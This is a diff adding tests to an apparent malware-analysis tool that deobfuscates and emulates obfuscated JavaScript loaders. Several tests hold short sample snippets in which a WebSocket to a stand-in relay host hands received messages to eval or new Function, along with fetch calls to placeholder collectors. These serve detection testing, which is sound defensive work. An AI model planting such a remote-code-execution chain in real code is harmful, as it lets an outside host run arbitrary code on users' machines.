@@ -7,7 +7,7 @@ import { fileURLToPath } from 'node:url';
 import { parse } from 'acorn';
 import { analyze, extractIndicators } from '../src/index.js';
 import { emulate, analyzeWithEmulation } from '../src/emulate.js';
-import { selfDefiningLoader, wrappedLoader } from './helpers/obfuscated.js';
+import { mangledLoader, selfDefiningLoader, wrappedLoader } from './helpers/obfuscated.js';
 
 const read = (path) => readFileSync(new URL(path, import.meta.url), 'utf8');
 const ids = (report) => report.findings.map((finding) => finding.id);
@@ -420,6 +420,61 @@ test('encoder output: lookups behind wrapper functions with offsets written as a
   const emulated = await analyzeWithEmulation(source);
   assert.equal(emulated.emulation.stopped, 'completed');
   assert.ok(ids(emulated).includes('dom-injection'), ids(emulated).join());
+});
+
+test('encoder output: short names reused across functions do not hide the accessor behind its aliases', async () => {
+  const source = mangledLoader();
+  const ran = await emulate(source);
+  assert.ok(ran.events.some((event) => event.kind === 'websocket' && event.url === 'wss://relay.collect.example.net/socket'), JSON.stringify(ran.events));
+  const report = analyze(source);
+  const { code } = report.deobfuscated;
+  assert.match(code, /new WebSocket\("wss:\/\/relay\.collect\.example\.net\/socket"\)/);
+  assert.match(code, /\.addEventListener\("message",/);
+  assert.match(code, /'method':"start"/);
+  assert.match(code, /JSON\.parse\(H\.data\)/);
+  // The string array, its accessor, the aliases of it and the rotation are gone; the payload beside the rotation stays.
+  assert.doesNotMatch(code, /a0c|a0d|parseInt|abcdefghijklmnopqrstuvwxyzABCDEF/);
+  assert.match(code, /void\(function\(\)\{/);
+  assert.ok(parses(code));
+  assert.deepEqual(report.indicators.websocketUrls, ['wss://relay.collect.example.net/socket']);
+  assert.ok(ids(report).includes('remote-code-execution-chain'), ids(report).join());
+  assert.equal(report.verdict.confidence, 'high', report.verdict.reasons.join(' | '));
+});
+
+test('a string array whose rotation cannot be solved makes the report say it could not read the code', () => {
+  // The same loader with the checksum's target changed: no rotation matches, so no string can be trusted.
+  const source = mangledLoader().replace(/\(a0d,(0x[0-9a-f]+)\),void/, (_, target) => `(a0d,0x${(Number(target) + 1).toString(16)}),void`);
+  assert.notEqual(source, mangledLoader());
+  const report = analyze(source);
+  assert.equal(report.verdict.confidence, 'low', report.verdict.reasons.join(' | '));
+  assert.ok(ids(report).includes('opaque-code'), ids(report).join());
+});
+
+test('variables spelled the same are told apart only where they really are different variables', () => {
+  const layerCodes = (source) => analyze(source).deobfuscated.layers.map((layer) => layer.code);
+  // Two functions each with their own k: each is read on its own.
+  assert.deepEqual(layerCodes("function a(){ var k = 'alert(1)'; eval(k); } function b(){ var k = 'x'; return k; } a(); b();"), ['alert(1)']);
+  // A function declared again in a block replaces the first one when the script runs: neither is assumed.
+  assert.deepEqual(layerCodes("function f(){ return 'alert(1)'; } { function f(){ return 'alert(2)'; } } eval(f());"), []);
+  // var in two blocks of one function is one variable, given two values.
+  assert.deepEqual(layerCodes("function h(){ if (a) { var s = 'alert(1)'; } else { var s = 'x'; } eval(s); } h();"), []);
+  // An undeclared name assigned in two functions is one global.
+  assert.deepEqual(layerCodes("function a(){ q = 'alert(1)'; } function b(){ q = 'alert(2)'; } a(); b(); eval(q);"), []);
+  // A closure that writes the outer variable makes it not a constant.
+  const closure = analyze("var u = 'https://one.example.net/a'; function set(){ u = 'https://two.example.net/b'; } set(); fetch(u);");
+  assert.match(closure.deobfuscated.code, /fetch\(u\)/);
+  // A function declared in a block is still the one variable of the enclosing function, and is read.
+  assert.deepEqual(analyze("if (c) { function g(){ return 'https://collect.example.net/x'; } } fetch(g());").indicators.urls, ['https://collect.example.net/x']);
+});
+
+test('a socket handler that hands the message to a function is followed into it, and only to code it runs', () => {
+  const chain = (helper) => ids(analyze(`${helper} var ws = new WebSocket('wss://relay.example.net/s'); ws.addEventListener('message', (e) => run(e.data));`))
+    .includes('remote-code-execution-chain');
+  assert.equal(chain('function run(code) { new Function(code)(); }'), true);
+  assert.equal(chain('function run(code) { step(code); } function step(text) { eval(text); }'), true);
+  assert.equal(chain('function run(data) { console.log(data); }'), false);
+  // A helper that only reaches the global object through Function is not running what the socket sent.
+  assert.equal(chain("function run(data) { var g = Function('return this')(); g.last = data; }"), false);
 });
 
 // --- pages without script ----------------------------------------------------------------------
